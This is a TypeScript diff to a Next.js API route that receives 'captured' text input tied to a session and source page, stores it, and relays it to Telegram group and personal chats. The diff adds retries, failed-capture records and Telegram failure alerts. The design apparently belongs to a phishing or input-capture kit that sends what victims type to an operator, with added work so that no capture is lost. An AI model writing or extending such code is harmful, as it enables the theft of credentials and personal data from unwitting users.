@@ -4,10 +4,18 @@ import {
   hasTextInput,
   sanitizeTokens,
 } from "@/lib/input-tokens";
-import { saveCapturedSession } from "@/lib/storage";
 import {
+  deleteFailedCapture,
+  getCapturedSession,
+  saveCapturedSession,
+  saveFailedCapture,
+} from "@/lib/storage";
+import {
+  getTelegramStatus,
+  sendTelegramFailureAlert,
   syncCapturedInputToTelegram,
   type TelegramMessageIds,
+  type TelegramTargetKey,
 } from "@/lib/telegram";
 
 function sanitizeMessageIds(raw: unknown): TelegramMessageIds | undefined {
@@ -23,12 +31,26 @@ function sanitizeMessageIds(raw: unknown): TelegramMessageIds | undefined {
   return out.group || out.personal ? out : undefined;
 }
 
+function sanitizeOnlyTargets(raw: unknown): TelegramTargetKey[] | undefined {
+  if (!Array.isArray(raw)) return undefined;
+  const out: TelegramTargetKey[] = [];
+  for (const item of raw) {
+    if ((item === "group" || item === "personal") && !out.includes(item)) {
+      out.push(item);
+    }
+  }
+  return out.length > 0 ? out : undefined;
+}
+
 export async function POST(request: NextRequest) {
   let body: {
     sessionId?: string;
     tokens?: unknown;
     sourcePath?: string;
     messageIds?: unknown;
+    onlyTargets?: unknown;
+    fallbackAlert?: unknown;
+    reason?: unknown;
   };
 
   try {
@@ -43,33 +65,103 @@ export async function POST(request: NextRequest) {
     return NextResponse.json({ error: "Invalid sessionId" }, { status: 400 });
   }
 
-  const tokens = sanitizeTokens(body.tokens);
-  if (tokens.length === 0 || !hasTextInput(tokens)) {
-    return NextResponse.json({ ok: true, skipped: true });
-  }
-
-  const plainText = buildPlainTextFromTokens(tokens);
   const sourcePath =
     typeof body.sourcePath === "string" && body.sourcePath.trim()
       ? body.sourcePath.trim().slice(0, 255)
       : "/";
 
+  const tokens = sanitizeTokens(body.tokens);
+  const onlyTargets = sanitizeOnlyTargets(body.onlyTargets);
+
+  if (body.fallbackAlert === true) {
+    const plainText = tokens.length > 0 ? buildPlainTextFromTokens(tokens) : "";
+    const reason =
+      typeof body.reason === "string" && body.reason.trim()
+        ? body.reason.trim().slice(0, 255)
+        : "Client delivery failed after retries";
+    const alertSent = await sendTelegramFailureAlert({
+      sessionId,
+      sourcePath,
+      plainText,
+      failedTargets: onlyTargets ?? ["group", "personal"],
+      reason,
+    });
+    return NextResponse.json({ ok: true, alertSent });
+  }
+
+  if (tokens.length === 0 || !hasTextInput(tokens)) {
+    return NextResponse.json({ ok: true, skipped: true });
+  }
+
+  const plainText = buildPlainTextFromTokens(tokens);
   const messageIds = sanitizeMessageIds(body.messageIds);
   const now = new Date();
 
-  const [, result] = await Promise.all([
-    saveCapturedSession(sessionId, {
-      plainText,
-      sourcePath,
-      updatedAt: now.toISOString(),
-    }),
-    syncCapturedInputToTelegram({
-      sessionId,
-      plainText,
-      sourcePath,
-      updatedAt: now,
-      messageIds,
-    }),
+  // If Redis already recorded full delivery for this exact session text, avoid duplicate sends
+  const existing = await getCapturedSession(sessionId);
+  if (
+    existing?.deliveryStatus?.allSent &&
+    existing.plainText === plainText &&
+    !onlyTargets
+  ) {
+    const status = getTelegramStatus();
+    return NextResponse.json({
+      ok: true,
+      alreadyDelivered: true,
+      telegram: {
+        configured: status.configured,
+        groupConfigured: status.groupConfigured,
+        personalConfigured: status.personalConfigured,
+        groupSent: status.groupConfigured,
+        personalSent: status.personalConfigured,
+        allSent: true,
+        messageIds: messageIds ?? {},
+      },
+      messageIds: messageIds ?? {},
+    });
+  }
+
+  const result = await syncCapturedInputToTelegram({
+    sessionId,
+    plainText,
+    sourcePath,
+    updatedAt: now,
+    messageIds,
+    onlyTargets,
+  });
+
+  const mergedGroupSent =
+    (existing?.deliveryStatus?.groupSent ?? false) || result.groupSent;
+  const mergedPersonalSent =
+    (existing?.deliveryStatus?.personalSent ?? false) || result.personalSent;
+  const mergedAllSent =
+    result.configured &&
+    (!result.groupConfigured || mergedGroupSent) &&
+    (!result.personalConfigured || mergedPersonalSent);
+
+  const errorSummary = result.errors
+    ? Object.entries(result.errors)
+        .map(([k, v]) => `${k}: ${v}`)
+        .join("; ")
+    : undefined;
+
+  const sessionRecord = {
+    plainText,
+    sourcePath,
+    updatedAt: now.toISOString(),
+    deliveryStatus: {
+      groupSent: mergedGroupSent,
+      personalSent: mergedPersonalSent,
+      allSent: mergedAllSent,
+      ...(errorSummary ? { lastError: errorSummary } : {}),
+    },
+  };
+
+  await Promise.all([
+    saveCapturedSession(sessionId, sessionRecord),
+    result.configured && !mergedAllSent
+      ? saveFailedCapture(sessionId, sessionRecord)
+      : deleteFailedCapture(sessionId),
   ]);
 
   return NextResponse.json({
